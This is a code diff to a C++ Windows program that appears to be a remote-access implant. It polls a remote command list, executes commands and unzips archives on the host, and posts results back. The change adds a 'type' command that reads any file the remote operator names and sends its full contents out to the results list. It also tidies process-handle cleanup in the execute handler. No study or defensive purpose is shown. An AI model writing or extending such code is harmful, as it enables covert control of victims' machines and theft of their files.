@@ -19,6 +19,7 @@
 #include <tlhelp32.h>
 #include <winhttp.h>
 #include "zip/zip.h"
+#include <fstream>
 
 std::atomic<int> g_commandPollIntervalSecs{10};
 
@@ -256,6 +257,9 @@ static void HandleExecute(const std::string& command, const std::string& resList
 
     PostResults(command, "Process started successfully (PID: " + std::to_string(pi.dwProcessId) + ").", resListId);
 
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+
     return;
 }
 
@@ -359,6 +363,24 @@ static void HandleUnZip(const std::string& zipPath, const std::string& destPath,
     } else {
         PostResults("unzip " + zipPath + " " + destPath, "Extraction failed. Error code: " + std::to_string(status), resListId);
     }
+}
+
+static void HandleType(const std::string& filePath, const std::string& resListId) {
+    std::ifstream file(filePath);
+    if (!file.is_open()) {
+        PostResults("type " + filePath, "Failed to open file.", resListId);
+        return;
+    }
+    // std::istreambuf_iterator<char>(file): Creates an input iterator pointing to the current character in the file's stream buffer (typically a std::ifstream). Unlike std::istream_iterator, istreambuf_iterator reads raw bytes directly without skipping whitespace or formatted characters.
+
+    // std::istreambuf_iterator<char>(): A default-constructed stream buffer iterator acts as the end-of-stream (EOF) sentinel.
+
+    // std::string content(...): Uses the range constructor of std::string to copy every character from the current position up to the EOF into memory in a single continuous allocation.
+    std::string content((std::istreambuf_iterator<char>(file)), std::istreambuf_iterator<char>());
+
+    PostResults("type " + filePath, "Content of the file:\n" + content, resListId);
+    file.close();
+    return;
 }
 
 static void CommandPollingLoop(const std::string& cmdListId, const std::string& resListId) {
@@ -515,6 +537,10 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
                         HandleUnZip(zipPath, destPath, resListId);
                     }
                 }
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("type ", 0) == 0) {
+                HandleType(command.substr(5), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (g_sessionActive) {
